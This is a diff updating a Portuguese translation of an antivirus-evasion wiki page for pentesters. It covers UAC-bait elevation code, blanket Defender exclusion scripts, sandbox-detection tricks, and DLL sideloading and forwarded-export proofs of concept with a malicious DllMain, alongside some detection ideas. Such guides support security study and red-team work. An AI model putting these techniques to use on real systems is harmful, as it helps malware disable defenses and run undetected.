@@ -1,21 +1,21 @@
-# Bypass de antivírus (AV)
+# <span class="translation-source-anchor" id="antivirus-av-bypass"></span>Evasão de antivírus (AV)
 
 {{#include ../banners/hacktricks-training.md}}
 
 **Esta página foi escrita originalmente por** [**@m2rc_p**](https://twitter.com/m2rc_p)**!**
 
-## Parar o Defender
+## <span class="translation-source-anchor" id="stop-defender"></span>Parar o Defender
 
-- [defendnot](https://github.com/es3n1n/defendnot): Uma ferramenta para impedir que o Windows Defender funcione.
-- [no-defender](https://github.com/es3n1n/no-defender): Uma ferramenta para impedir que o Windows Defender funcione, simulando outro AV.
+- [defendnot](https://github.com/es3n1n/defendnot): uma ferramenta para impedir o funcionamento do Windows Defender.
+- [no-defender](https://github.com/es3n1n/no-defender): uma ferramenta para impedir o funcionamento do Windows Defender, fingindo ser outro antivírus.
 - [Desativar o Defender se você for administrador](basic-powershell-for-pentesters/README.md)
 
-### Isca de UAC no estilo de instalador antes de adulterar o Defender
+### <span class="translation-source-anchor" id="installer-style-uac-bait-before-tampering-with-defender"></span>Isca de UAC no estilo de instalador antes de adulterar o Defender
 
-Loaders públicos disfarçados de cheats de jogos frequentemente são distribuídos como instaladores Node.js/Nexe não assinados, que primeiro **pedem elevação ao usuário** e só então neutralizam o Defender. O fluxo é simples:
+Carregadores públicos disfarçados de trapaças de jogos frequentemente são distribuídos como instaladores não assinados de Node.js/Nexe que primeiro **solicitam elevação ao usuário** e só então neutralizam o Defender. O fluxo é simples:
 
-1. Verifique se há contexto administrativo com `net session`. O comando só é executado com sucesso quando quem o chama tem direitos de administrador; portanto, uma falha indica que o loader está sendo executado como usuário padrão.
-2. Relance imediatamente a si mesmo com o verbo `RunAs` para acionar o prompt esperado de consentimento do UAC, preservando a linha de comando original.
+1. Verifica se há contexto administrativo com `net session`. O comando só é bem-sucedido quando quem o executa tem direitos de administrador; portanto, uma falha indica que o carregador está sendo executado como usuário padrão.
+2. Reinicia-se imediatamente com o verbo `RunAs` para acionar a esperada solicitação de consentimento do UAC, preservando a linha de comando original.
 
 ```powershell
 if (-not (net session 2>$null)) {
@@ -24,11 +24,11 @@ if (-not (net session 2>$null)) {
 }
 ```
 
-As vítimas já acreditam que estão instalando software “crackeado”, então geralmente aceitam o prompt, concedendo ao malware os privilégios necessários para alterar a política do Defender.<sup>[[26]](#references)</sup>
+As vítimas já acreditam que estão instalando software “crackeado”, então geralmente aceitam a solicitação, concedendo ao malware os direitos necessários para alterar a política do Defender.<sup>[[26]](#references)</sup>
 
-### Exclusões abrangentes de `MpPreference` para cada letra de unidade
+### <span class="translation-source-anchor" id="blanket-mppreference-exclusions-for-every-drive-letter"></span>Exclusões abrangentes de `MpPreference` para cada letra de unidade
 
-Depois de obter privilégios elevados, as cadeias no estilo GachiLoader maximizam os pontos cegos do Defender em vez de desativar o serviço diretamente. Primeiro, o loader encerra o watchdog da GUI (`taskkill /F /IM SecHealthUI.exe`) e, em seguida, aplica **exclusões extremamente abrangentes** para que todos os perfis de usuário, diretórios do sistema e discos removíveis fiquem fora do alcance da verificação:
+Depois de obter elevação, cadeias no estilo GachiLoader maximizam os pontos cegos do Defender em vez de desativar o serviço por completo. Primeiro, o carregador encerra o monitor da interface gráfica (`taskkill /F /IM SecHealthUI.exe`) e, em seguida, adiciona **exclusões extremamente abrangentes** para que todos os perfis de usuário, diretórios do sistema e discos removíveis fiquem fora do alcance da verificação:
 
 ```powershell
 $targets = @('C:\Users\', 'C:\ProgramData\', 'C:\Windows\')
@@ -39,44 +39,44 @@ Add-MpPreference -ExclusionExtension '.sys'
 
 Principais observações:
 
-- O loop percorre todos os sistemas de arquivos montados (D:\, E:\, pendrives USB etc.), então **qualquer payload futuro gravado em qualquer lugar do disco será ignorado**.
-- A exclusão da extensão `.sys` é preventiva: os atacantes mantêm a opção de carregar drivers não assinados mais tarde sem precisar mexer novamente no Defender.
-- Todas as alterações ficam em `HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions`, permitindo que etapas posteriores confirmem que as exclusões persistem ou as ampliem sem acionar o UAC novamente.
+- O loop percorre todos os sistemas de arquivos montados (D:\, E:\, pen drives USB etc.) para que **qualquer carga futura gravada em qualquer lugar do disco seja ignorada**.
+- A exclusão da extensão `.sys` é preventiva: os invasores reservam a opção de carregar drivers não assinados posteriormente sem voltar a mexer no Defender.
+- Todas as alterações são gravadas em `HKLM\SOFTWARE\Microsoft\Windows Defender\Exclusions`, permitindo que estágios posteriores confirmem que as exclusões persistem ou as ampliem sem acionar o UAC novamente.
 
-Como nenhum serviço do Defender é interrompido, verificações superficiais de integridade continuam informando que o “antivírus está ativo”, embora a inspeção em tempo real nunca examine esses caminhos.<sup>[[26]](#references)</sup>
+Como nenhum serviço do Defender é interrompido, verificações superficiais de integridade continuam informando que o “antivírus está ativo”, embora a inspeção em tempo real nunca verifique esses caminhos.<sup>[[26]](#references)</sup>
 
-## **Metodologia de Evasão de AV**
+## <span class="translation-source-anchor" id="av-evasion-methodology"></span>**Metodologia de evasão de antivírus**
 
-Atualmente, os AVs usam diferentes métodos para verificar se um arquivo é malicioso: detecção estática, análise dinâmica e, nos EDRs mais avançados, análise comportamental.
+Atualmente, os antivírus usam métodos diferentes para verificar se um arquivo é malicioso: detecção estática, análise dinâmica e, no caso dos EDRs mais avançados, análise comportamental.
 
-### **Detecção estática**
+### <span class="translation-source-anchor" id="static-detection"></span>**Detecção estática**
 
-A detecção estática é feita sinalizando strings maliciosas conhecidas ou sequências de bytes em um binário ou script, além de extrair informações do próprio arquivo (por exemplo, descrição do arquivo, nome da empresa, assinaturas digitais, ícone, checksum etc.). Isso significa que o uso de ferramentas públicas conhecidas pode fazer com que você seja detectado mais facilmente, pois elas provavelmente já foram analisadas e sinalizadas como maliciosas. Há algumas maneiras de contornar esse tipo de detecção:
+A detecção estática é feita identificando cadeias de caracteres maliciosas conhecidas ou sequências de bytes em um binário ou script, além de extrair informações do próprio arquivo (por exemplo, descrição do arquivo, nome da empresa, assinaturas digitais, ícone, soma de verificação etc.). Isso significa que o uso de ferramentas públicas conhecidas pode fazer com que você seja detectado mais facilmente, pois elas provavelmente já foram analisadas e identificadas como maliciosas. Há algumas maneiras de contornar esse tipo de detecção:
 
 - **Criptografia**
 
-Se você criptografar o binário, não haverá como o AV detectar seu programa, mas será necessário algum tipo de loader para descriptografar e executar o programa na memória.
+Se você criptografar o binário, o AV não conseguirá detectar seu programa, mas será necessário algum tipo de carregador para descriptografá-lo e executar o programa na memória.
 
-- **Obfuscação**
+- **Ofuscação**
 
-Às vezes, basta alterar algumas strings no binário ou script para passar pelo AV, mas isso pode ser uma tarefa demorada, dependendo do que você está tentando ofuscar.
+Às vezes, basta alterar algumas strings no binário ou script para que ele passe pelo AV, mas isso pode ser uma tarefa demorada, dependendo do que você está tentando ofuscar.
 
 - **Ferramentas personalizadas**
 
 Se você desenvolver suas próprias ferramentas, não haverá assinaturas maliciosas conhecidas, mas isso exige muito tempo e esforço.
 
 > [!TIP]
-> Uma boa forma de verificar a detecção estática do Windows Defender é usar o [ThreatCheck](https://github.com/rasta-mouse/ThreatCheck). Basicamente, ele divide o arquivo em vários segmentos e solicita ao Defender que examine cada um individualmente. Assim, consegue indicar exatamente quais strings ou bytes do seu binário foram sinalizados.
+> Uma boa maneira de verificar a detecção estática do Windows Defender é usar o [ThreatCheck](https://github.com/rasta-mouse/ThreatCheck). Basicamente, ele divide o arquivo em vários segmentos e solicita ao Defender que verifique cada um individualmente. Assim, ele pode indicar exatamente quais strings ou bytes do seu binário foram sinalizados.
 
-Recomendo muito que você confira esta [playlist do YouTube](https://www.youtube.com/playlist?list=PLj05gPj8rk_pkb12mDe4PgYZ5qPxhGKGf) sobre Evasão de AV prática.
+Recomendo muito que você confira esta [playlist do YouTube](https://www.youtube.com/playlist?list=PLj05gPj8rk_pkb12mDe4PgYZ5qPxhGKGf) sobre técnicas práticas para escapar da detecção por AV.
 
-### Testes offline de atributos PE para classificadores estáticos
+### <span class="translation-source-anchor" id="offline-pe-feature-tests-for-static-classifiers"></span>Testes offline de recursos de PE para classificadores estáticos
 
-Bytes de payloads compactados ou criptografados são apenas uma das entradas de um classificador estático. O EMBER2024 extrai atributos PE, incluindo imports, exports, seções, cabeçalhos e dados Authenticode.<sup>[[48]](#references)</sup> Em um experimento com um loader, adicionar 141 imports com aparência benigna reduziu em 93% a pontuação de risco do EMBER2024, enquanto imports associados a malware a aumentaram. Esse resultado se aplica àquele modelo e àquelas amostras; não é um bypass confiável de um produto específico de AV/EDR.<sup>[[50]](#references)</sup>
+Os bytes de uma carga útil compactada ou criptografada são apenas uma das entradas de um classificador estático. O EMBER2024 extrai recursos de PE, incluindo importações, exportações, seções, cabeçalhos e dados do Authenticode.<sup>[[48]](#references)</sup> Em um experimento com um carregador, adicionar 141 importações com aparência benigna reduziu em 93% a pontuação de maliciosidade do EMBER2024, enquanto importações associadas a malware a elevaram. Esse é um resultado para aquele modelo e aquelas amostras, não um método confiável para contornar um produto AV/EDR específico.<sup>[[50]](#references)</sup>
 
-Para um teste autorizado de loader, mantenha o payload e o caminho de execução constantes, altere uma variável de build planejada por variante e compare as pontuações offline. Inspecione os atributos PE resultantes, pois uma alteração de build pode afetar mais de um grupo de atributos.<sup>[[49]](#references)[[50]](#references)</sup> Para manter os imports planejados na IAT, chame as APIs Win32 escolhidas em código alcançável. Varie a seleção e distribua os pontos de chamada entre builds, em vez de criar uma função de camuflagem fixa que possa se tornar uma assinatura. O experimento também relatou pontuações menores com assinatura de código válida, entradas de export e mais funções que aumentam o `.pdata`; uma assinatura inválida teve pouco efeito, e o efeito do `.pdata` foi pequeno.<sup>[[50]](#references)</sup>
+Em um teste autorizado de carregador, mantenha a carga útil e o caminho de execução constantes, altere uma variável de compilação planejada por variante e compare as pontuações offline. Inspecione os recursos de PE resultantes, pois uma alteração na compilação pode afetar mais de um grupo de recursos.<sup>[[49]](#references)[[50]](#references)</sup> Para manter as importações planejadas na IAT, chame as APIs Win32 escolhidas a partir de código alcançável. Varie a seleção e distribua os pontos de chamada entre as compilações, em vez de criar uma função fixa de camuflagem que possa se tornar uma assinatura. O experimento também relatou pontuações mais baixas com assinatura de código válida, entradas de exportação e mais funções que aumentam `.pdata`; assinaturas inválidas tiveram pouco efeito, e o efeito de `.pdata` foi pequeno.<sup>[[50]](#references)</sup>
 
-O pacote `thrember` fornece extração de atributos e modelos de benchmark. Depois de instalá-lo, use `thrember.download_models("models")` com um diretório `models` já existente e, em seguida, execute o scorer a partir do diretório pai: o helper de download altera o diretório de trabalho atual. O classificador PE pode pontuar um diretório de builds sem enviá-los a um serviço de análise:<sup>[[48]](#references)</sup>
+O pacote `thrember` fornece extração de recursos e modelos de benchmark. Depois de instalá-lo, use `thrember.download_models("models")` com um diretório `models` existente e, em seguida, execute o avaliador a partir do diretório pai: a função auxiliar de download altera o diretório de trabalho atual. O classificador de PE pode avaliar uma pasta de compilações sem enviá-las a um serviço de verificação:<sup>[[48]](#references)</sup>
 
 ```python
 from pathlib import Path
@@ -88,48 +88,48 @@ for sample in sorted(Path("builds").glob("*.exe")):
     print(sample, thrember.predict_sample(model, sample.read_bytes()))
 ```
 
-Mantenha fixas as versões do modelo e do extrator de características durante a comparação. Um score offline mais baixo mostra apenas como esse classificador reage ao binário alterado; não comprova evasão de análise comportamental, emulação ou de um modelo diferente do fornecedor.<sup>[[49]](#references)[[50]](#references)</sup> Para [polimorfismo por build e camuflagem do binário externo em payloads virtualizados](virtualized-payload-execution.md#camouflaging-the-outer-go-executable), consulte o modelo de execução separado.
+Mantenha fixas as versões do modelo e do extrator de recursos durante a comparação. Uma pontuação offline mais baixa apenas mostra como esse classificador reage ao binário alterado; ela não comprova que houve evasão da análise comportamental, da emulação, ou de um modelo diferente de um fornecedor.<sup>[[49]](#references)[[50]](#references)</sup> Para conhecer a [polimorfia por compilação e a camuflagem do binário externo em cargas úteis virtualizadas](virtualized-payload-execution.md#camouflaging-the-outer-go-executable), consulte o modelo de execução separado.
 
-### **Análise dinâmica**
+### <span class="translation-source-anchor" id="dynamic-analysis"></span>**Análise dinâmica**
 
-Análise dinâmica é quando o AV executa seu binário em um sandbox e observa atividades maliciosas (por exemplo, tentar descriptografar e ler as senhas do navegador, fazer um minidump do LSASS etc.). Essa parte pode ser um pouco mais complicada, mas aqui estão algumas coisas que você pode fazer para evadir sandboxes.
+A análise dinâmica ocorre quando o antivírus executa seu binário em uma sandbox e observa atividades maliciosas (por exemplo, tentar descriptografar e ler as senhas do navegador, fazer um minidump do LSASS etc.). Esta parte pode ser um pouco mais complicada, mas veja algumas coisas que você pode fazer para escapar das sandboxes.
 
-- **Aguardar antes da execução** Dependendo de como isso é implementado, pode ser uma ótima maneira de contornar a análise dinâmica do AV. Os AVs têm pouquíssimo tempo para verificar arquivos sem interromper o fluxo de trabalho do usuário, então longas esperas podem atrapalhar a análise dos binários. O problema é que muitos sandboxes de AV podem simplesmente ignorar a espera, dependendo de como ela é implementada.
-- **Verificar os recursos da máquina** Geralmente, os sandboxes têm poucos recursos disponíveis (por exemplo, < 2GB de RAM); caso contrário, poderiam deixar a máquina do usuário mais lenta. Você também pode ser criativo: por exemplo, verificar a temperatura da CPU ou até a velocidade das ventoinhas. Nem tudo será implementado no sandbox.
-- **Verificações específicas da máquina** Se você quiser atingir um usuário cuja estação de trabalho esteja conectada ao domínio "contoso.local", pode verificar o domínio do computador para ver se corresponde ao que você especificou. Se não corresponder, você pode fazer o programa encerrar.
+- **Aguardar antes da execução** Dependendo de como é implementado, pode ser uma ótima maneira de contornar a análise dinâmica do antivírus. Os antivírus têm pouquíssimo tempo para analisar arquivos sem interromper o fluxo de trabalho do usuário; por isso, longos períodos de espera podem atrapalhar a análise de binários. O problema é que muitas sandboxes de antivírus podem simplesmente pular a espera, dependendo de como isso é implementado.
+- **Verificar os recursos da máquina** Geralmente, as sandboxes têm pouquíssimos recursos disponíveis (por exemplo, < 2 GB de RAM); caso contrário, poderiam deixar a máquina do usuário mais lenta. Você também pode ser bastante criativo aqui, por exemplo, verificando a temperatura da CPU ou até a velocidade das ventoinhas; nem tudo estará implementado na sandbox.
+- **Verificações específicas da máquina** Se você quiser atingir um usuário cuja estação de trabalho esteja associada ao domínio "contoso.local", pode verificar o domínio do computador para ver se corresponde ao que você especificou. Se não corresponder, pode fazer seu programa sair.
 
-Acontece que o nome do computador do Sandbox do Microsoft Defender é HAL9TH. Portanto, você pode verificar o nome do computador no seu malware antes da detonação. Se o nome corresponder a HAL9TH, isso significa que você está dentro do sandbox do Defender, e então pode fazer o programa encerrar.
+Acontece que o nome do computador da sandbox do Microsoft Defender é HAL9TH. Portanto, você pode verificar o nome do computador no seu malware antes da detonação. Se o nome corresponder a HAL9TH, isso significa que você está dentro da sandbox do Defender; nesse caso, pode fazer seu programa sair.
 
 <figure><img src="../images/image (209).png" alt=""><figcaption><p>fonte: <a href="https://youtu.be/StSLxFbVz0M?t=1439">https://youtu.be/StSLxFbVz0M?t=1439</a></p></figcaption></figure>
 
-Outras ótimas dicas de [@mgeeky](https://twitter.com/mariuszbit) para lidar com sandboxes
+Algumas outras dicas muito boas de [@mgeeky](https://twitter.com/mariuszbit) para se opor às sandboxes
 
-<figure><img src="../images/image (248).png" alt=""><figcaption><p>canal #malware-dev do <a href="https://discord.com/servers/red-team-vx-community-1012733841229746240">Red Team VX Discord</a></p></figcaption></figure>
+<figure><img src="../images/image (248).png" alt=""><figcaption><p><a href="https://discord.com/servers/red-team-vx-community-1012733841229746240">Discord Red Team VX</a> canal #malware-dev</p></figcaption></figure>
 
-Como já dissemos nesta publicação, **ferramentas públicas** acabarão sendo **detectadas**, então você deve se perguntar:
+Como dissemos anteriormente nesta publicação, **ferramentas públicas** acabarão **sendo detectadas**; portanto, você deve se perguntar:
 
-Por exemplo, se você quiser fazer dump do LSASS, **precisa mesmo usar mimikatz**? Ou poderia usar outro projeto menos conhecido que também faz dump do LSASS?
+Por exemplo, se você quiser extrair o LSASS, **precisa mesmo usar o mimikatz**? Ou poderia usar outro projeto menos conhecido que também extrai o LSASS?
 
-A resposta certa provavelmente é a segunda opção. Tomando o mimikatz como exemplo, ele provavelmente é uma das ferramentas — se não a ferramenta — mais sinalizadas por AVs e EDRs. Embora o projeto em si seja muito bom, também é um pesadelo contornar AVs com ele. Então, procure alternativas para o que você está tentando fazer.
+A resposta certa provavelmente é a segunda opção. Tomando o mimikatz como exemplo, ele provavelmente é uma das ferramentas — se não a ferramenta — mais sinalizadas pelos antivírus e EDRs. Embora o projeto em si seja muito interessante, também é um pesadelo contornar os antivírus usando-o; então, procure alternativas para alcançar o que deseja.
 
 > [!TIP]
-> Ao modificar seus payloads para evasão, lembre-se de **desativar o envio automático de amostras** no Defender e, por favor, **NÃO ENVIE PARA O VIRUSTOTAL** se seu objetivo for obter evasão a longo prazo. Se quiser verificar se um AV específico detecta seu payload, instale-o em uma VM, tente desativar o envio automático de amostras e faça os testes até ficar satisfeito com o resultado.
+> Ao modificar seus payloads para escapar da detecção, lembre-se de **desativar o envio automático de amostras** no Defender e, por favor, falando sério, **NÃO ENVIE PARA O VIRUSTOTAL** se seu objetivo é escapar da detecção a longo prazo. Se quiser verificar se um antivírus específico detecta seu payload, instale-o em uma VM, tente desativar o envio automático de amostras e teste-o lá até ficar satisfeito com o resultado.
 
-## EXEs vs DLLs
+## <span class="translation-source-anchor" id="exes-vs-dlls"></span>Executáveis versus DLLs
 
-Sempre que possível, **priorize o uso de DLLs para evasão**. Na minha experiência, arquivos DLL geralmente são **muito menos detectados e analisados**, então esse é um truque bem simples para evitar a detecção em alguns casos (se o seu payload puder ser executado como DLL, é claro).
+Sempre que possível, **priorize o uso de DLLs para escapar da detecção**. Na minha experiência, os arquivos DLL costumam ser **bem menos detectados** e analisados; por isso, é um truque muito simples para evitar a detecção em alguns casos (desde que seu payload possa ser executado como uma DLL, é claro).
 
 Como podemos ver nesta imagem, um payload DLL do Havoc tem uma taxa de detecção de 4/26 no antiscan.me, enquanto o payload EXE tem uma taxa de detecção de 7/26.
 
-<figure><img src="../images/image (1130).png" alt=""><figcaption><p>comparação no antiscan.me entre um payload EXE normal do Havoc e uma DLL normal do Havoc</p></figcaption></figure>
+<figure><img src="../images/image (1130).png" alt=""><figcaption><p>comparação no antiscan.me entre um payload EXE normal do Havoc e um DLL normal do Havoc</p></figcaption></figure>
 
-Agora, vamos mostrar alguns truques que você pode usar com arquivos DLL para ficar ainda mais furtivo.
+Agora mostraremos alguns truques que você pode usar com arquivos DLL para ser muito mais furtivo.
 
-## DLL Sideloading & Proxying
+## <span class="translation-source-anchor" id="dll-sideloading--proxying"></span>Carregamento lateral e proxy de DLL
 
-**DLL Sideloading** aproveita a ordem de busca de DLL usada pelo loader, colocando o aplicativo vítima e o(s) payload(s) malicioso(s) lado a lado.
+**O carregamento lateral de DLL** aproveita a ordem de pesquisa de DLLs usada pelo carregador, posicionando o aplicativo vítima e os payloads maliciosos lado a lado.
 
-Você pode verificar quais programas são suscetíveis a DLL Sideloading usando o [Siofra](https://github.com/Cybereason/siofra) e o seguinte script de PowerShell:
+Você pode verificar quais programas são suscetíveis ao carregamento lateral de DLL usando o [Siofra](https://github.com/Cybereason/siofra) e o seguinte script do PowerShell:
 
 ```bash
 Get-ChildItem -Path "C:\Program Files\" -Filter *.exe -Recurse -File -Name| ForEach-Object {
@@ -138,15 +138,15 @@ Get-ChildItem -Path "C:\Program Files\" -Filter *.exe -Recurse -File -Name| ForE
 }
 ```
 
-Este comando exibirá a lista de programas suscetíveis a DLL hijacking em "C:\Program Files\\" e os arquivos DLL que eles tentam carregar.
+Este comando exibirá a lista de programas suscetíveis a sequestro de DLL dentro de "C:\Program Files\\" e os arquivos DLL que eles tentam carregar.
 
-Recomendo muito que você **explore por conta própria programas suscetíveis a DLL Hijacking/Sideloading**. Essa técnica é bastante furtiva quando executada corretamente, mas, se você usar programas conhecidos publicamente por serem suscetíveis a DLL Sideloading, poderá ser detectado facilmente.
+Recomendo muito que você **explore por conta própria programas suscetíveis a DLL Hijacking/Sideloading**; essa técnica é bastante furtiva quando executada corretamente, mas você pode ser pego facilmente se usar programas de DLL Sideloading conhecidos publicamente.
 
-Apenas colocar uma DLL maliciosa com o nome que um programa espera carregar não fará com que seu payload seja carregado, pois o programa espera encontrar funções específicas dentro dessa DLL. Para resolver esse problema, usaremos outra técnica chamada **DLL Proxying/Forwarding**.
+Apenas colocar uma DLL maliciosa com o nome que um programa espera carregar não fará com que seu payload seja carregado, pois o programa espera encontrar algumas funções específicas dentro dessa DLL. Para corrigir esse problema, usaremos outra técnica chamada **DLL Proxying/Forwarding**.
 
-**DLL Proxying** encaminha as chamadas que um programa faz da DLL proxy (e maliciosa) para a DLL original, preservando assim a funcionalidade do programa e permitindo executar seu payload.
+O **DLL Proxying** encaminha as chamadas feitas pelo programa da DLL proxy (e maliciosa) para a DLL original, preservando assim a funcionalidade do programa e permitindo executar seu payload.
 
-Vou usar o projeto [SharpDLLProxy](https://github.com/Flangvik/SharpDllProxy), de [@flangvik](https://twitter.com/Flangvik/).
+Usarei o projeto [SharpDLLProxy](https://github.com/Flangvik/SharpDllProxy) de [@flangvik](https://twitter.com/Flangvik/)
 
 Estas são as etapas que segui:
 
@@ -169,25 +169,25 @@ Estes são os resultados:
 
 <figure><img src="../images/dll_sideloading_demo.gif" alt=""><figcaption></figcaption></figure>
 
-Tanto nosso shellcode (codificado com [SGN](https://github.com/EgeBalci/sgn)) quanto a proxy DLL têm uma taxa de detecção de 0/26 no [antiscan.me](https://antiscan.me)! Eu diria que isso foi um sucesso.
+Tanto nosso shellcode (codificado com [SGN](https://github.com/EgeBalci/sgn)) quanto a DLL proxy têm uma taxa de detecção de 0/26 em [antiscan.me](https://antiscan.me)! Eu diria que isso é um sucesso.
 
 <figure><img src="../images/image (193).png" alt=""><figcaption></figcaption></figure>
 
 > [!TIP]
-> Eu **recomendo muito** que você assista ao [VOD da twitch de S3cur3Th1sSh1t](https://www.twitch.tv/videos/1644171543) sobre DLL Sideloading e também ao [vídeo de ippsec](https://www.youtube.com/watch?v=3eROsG_WNpE) para aprender mais sobre o que discutimos com mais profundidade.
+> Recomendo **muito** que você assista ao [VOD da transmissão de S3cur3Th1sSh1t no Twitch](https://www.twitch.tv/videos/1644171543) sobre DLL Sideloading e também ao [vídeo do ippsec](https://www.youtube.com/watch?v=3eROsG_WNpE) para aprender mais sobre o que discutimos em maior profundidade.
 
-### Abusing Forwarded Exports (ForwardSideLoading)
+### <span class="translation-source-anchor" id="abusing-forwarded-exports-forwardsideloading"></span>Abuso de exports encaminhados (ForwardSideLoading)
 
-Módulos PE do Windows podem exportar funções que, na verdade, são "forwarders": em vez de apontar para código, a entrada de exportação contém uma string ASCII no formato `TargetDll.TargetFunc`. Quando um chamador resolve a exportação, o loader do Windows:
+Módulos PE do Windows podem exportar funções que são, na verdade, "forwarders": em vez de apontar para código, a entrada de exportação contém uma string ASCII no formato `TargetDll.TargetFunc`. Quando um chamador resolve a exportação, o carregador do Windows:
 
-- Carrega `TargetDll` se ainda não estiver carregado
-- Resolve `TargetFunc` a partir dele
+- Carrega `TargetDll` se ainda não estiver carregada
+- Resolve `TargetFunc` a partir dela
 
 Comportamentos importantes a entender:
-- Se `TargetDll` for uma KnownDLL, ela é fornecida pelo namespace protegido KnownDLLs (por exemplo, ntdll, kernelbase, ole32).<sup>[[15]](#references)</sup>
-- Se `TargetDll` não for uma KnownDLL, a ordem normal de pesquisa de DLLs será usada, incluindo o diretório do módulo que está realizando a resolução do forward.
+- Se `TargetDll` for uma KnownDLL, ela será fornecida pelo namespace protegido KnownDLLs (por exemplo, ntdll, kernelbase, ole32).<sup>[[15]](#references)</sup>
+- Se `TargetDll` não for uma KnownDLL, a ordem normal de busca de DLL será usada, incluindo o diretório do módulo que está realizando a resolução do encaminhamento.
 
-Isso possibilita uma primitiva indireta de sideloading: encontrar uma DLL assinada que exporte uma função encaminhada para um nome de módulo que não seja KnownDLL e, em seguida, colocar essa DLL assinada no mesmo diretório que uma DLL controlada pelo atacante, cujo nome seja exatamente igual ao do módulo de destino encaminhado. Quando a exportação encaminhada é invocada, o loader resolve o encaminhamento e carrega sua DLL do mesmo diretório, executando seu DllMain.<sup>[[13]](#references)</sup>
+Isso possibilita uma primitiva indireta de sideloading: encontre uma DLL assinada que exporte uma função encaminhada para um nome de módulo que não seja uma KnownDLL e, em seguida, coloque essa DLL assinada junto a uma DLL controlada pelo atacante, cujo nome seja exatamente igual ao do módulo de destino encaminhado. Quando a exportação encaminhada é invocada, o carregador resolve o encaminhamento e carrega sua DLL do mesmo diretório, executando seu DllMain.<sup>[[13]](#references)</sup>
 
 Exemplo observado no Windows 11:
 
@@ -195,14 +195,14 @@ Exemplo observado no Windows 11:
 keyiso.dll KeyIsoSetAuditingInterface -> NCRYPTPROV.SetAuditingInterface
 ```
 
-`NCRYPTPROV.dll` não é uma KnownDLL, portanto é resolvida pela ordem de pesquisa normal.
+`NCRYPTPROV.dll` não é uma KnownDLL, então é resolvida pela ordem normal de busca.
 
 PoC (copiar e colar):
-1) Copie a DLL de sistema assinada para uma pasta com permissão de escrita
+1) Copie a DLL de sistema assinada para uma pasta com permissão de gravação
 ```
 copy C:\Windows\System32\keyiso.dll C:\test\
 ```
-2) Coloque uma `NCRYPTPROV.dll` maliciosa na mesma pasta. Um `DllMain` mínimo é suficiente para obter execução de código; você não precisa implementar a função encaminhada para acionar o `DllMain`.
+2) Coloque uma `NCRYPTPROV.dll` maliciosa na mesma pasta. Um DllMain mínimo basta para obter execução de código; você não precisa implementar a função encaminhada para acionar o DllMain.
 ```c
 // x64: x86_64-w64-mingw32-gcc -shared -o NCRYPTPROV.dll ncryptprov.c
 #include <windows.h>
@@ -214,36 +214,36 @@ BOOL WINAPI DllMain(HINSTANCE hinst, DWORD reason, LPVOID reserved){
     return TRUE;
 }
 ```
-3) Acione o forward com um LOLBin assinado:
+3) Acione o encaminhamento com um LOLBin assinado:
 ```
 rundll32.exe C:\test\keyiso.dll, KeyIsoSetAuditingInterface
 ```
 
 Comportamento observado:
-- rundll32 (assinado) carrega a `keyiso.dll` side-by-side (assinada)
-- Ao resolver `KeyIsoSetAuditingInterface`, o loader segue o encaminhamento para `NCRYPTPROV.SetAuditingInterface`
-- Em seguida, o loader carrega `NCRYPTPROV.dll` de `C:\test` e executa sua `DllMain`
-- Se `SetAuditingInterface` não estiver implementada, você verá um erro "missing API" somente depois que `DllMain` já tiver sido executada
+- rundll32 (assinado) carrega a `keyiso.dll` lado a lado (assinada)
+- Ao resolver `KeyIsoSetAuditingInterface`, o carregador segue o encaminhamento para `NCRYPTPROV.SetAuditingInterface`
+- Em seguida, o carregador carrega `NCRYPTPROV.dll` de `C:\test` e executa seu `DllMain`
+- Se `SetAuditingInterface` não estiver implementada, você receberá um erro de "API ausente" somente depois que `DllMain` já tiver sido executado
 
-Dicas de hunting:
-- Concentre-se em exports encaminhados cujo módulo de destino não seja uma KnownDLL. As KnownDLLs estão listadas em `HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\KnownDLLs`.
-- Você pode enumerar exports encaminhados com ferramentas como:
+Dicas para investigar:
+- Concentre-se em exportações encaminhadas cujo módulo de destino não seja uma KnownDLL. As KnownDLLs estão listadas em `HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\KnownDLLs`.
+- Você pode enumerar exportações encaminhadas com ferramentas como:
 ```
 dumpbin /exports C:\Windows\System32\keyiso.dll
 # forwarders appear with a forwarder string e.g., NCRYPTPROV.SetAuditingInterface
 ```
-- Consulte o inventário de forwarders do Windows 11 para procurar candidatos: https://hexacorn.com/d/apis_fwd.txt<sup>[[14]](#references)</sup>
+- Consulte o inventário de encaminhadores do Windows 11 para procurar candidatos: https://hexacorn.com/d/apis_fwd.txt<sup>[[14]](#references)</sup>
 
 Ideias de detecção/defesa:
-- Monitore LOLBins (por exemplo, rundll32.exe) carregando DLLs assinadas de caminhos que não sejam do sistema, seguidas do carregamento de DLLs que não sejam KnownDLLs com o mesmo nome base desse diretório
+- Monitore LOLBins (por exemplo, rundll32.exe) carregando DLLs assinadas de caminhos fora do sistema, seguidas pelo carregamento de DLLs que não são KnownDLLs com o mesmo nome-base, a partir desse diretório
 - Gere alertas para cadeias de processos/módulos como: `rundll32.exe` → `keyiso.dll` fora do sistema → `NCRYPTPROV.dll` em caminhos graváveis pelo usuário
 - Aplique políticas de integridade de código (WDAC/AppLocker) e negue permissões de gravação e execução nos diretórios de aplicativos
 
-## [**Freeze**](https://github.com/optiv/Freeze)
+## <span class="translation-source-anchor" id="freeze"></span>[**Congele**](https://github.com/optiv/Freeze)
 
-`Freeze é um toolkit de payload para contornar EDRs usando processos suspensos, syscalls diretas e métodos alternativos de execução`
+`Freeze is a payload toolkit for bypassing EDRs using suspended processes, direct syscalls, and alternative execution methods`
 
-Você pode usar o Freeze para carregar e executar seu shellcode de forma furtiva.
+Você pode usar o Freeze para carregar e executar seu shellcode de maneira furtiva.
 
 ```
 Git clone the Freeze repo and build it (git clone https://github.com/optiv/Freeze.git && cd Freeze && go build Freeze.go)
@@ -255,22 +255,22 @@ Git clone the Freeze repo and build it (git clone https://github.com/optiv/Freez
 <figure><img src="../images/freeze_demo_hacktricks.gif" alt=""><figcaption></figcaption></figure>
 
 > [!TIP]
-> Evasão é apenas um jogo de gato e rato: o que funciona hoje pode ser detectado amanhã. Portanto, nunca dependa de apenas uma ferramenta; se possível, tente encadear várias técnicas de evasão.
+> A evasão é um eterno jogo de gato e rato: o que funciona hoje pode ser detectado amanhã. Portanto, nunca dependa de apenas uma ferramenta; se possível, tente combinar várias técnicas de evasão.
 
-## Syscalls diretas/indiretas e resolução de SSN (SysWhispers4)
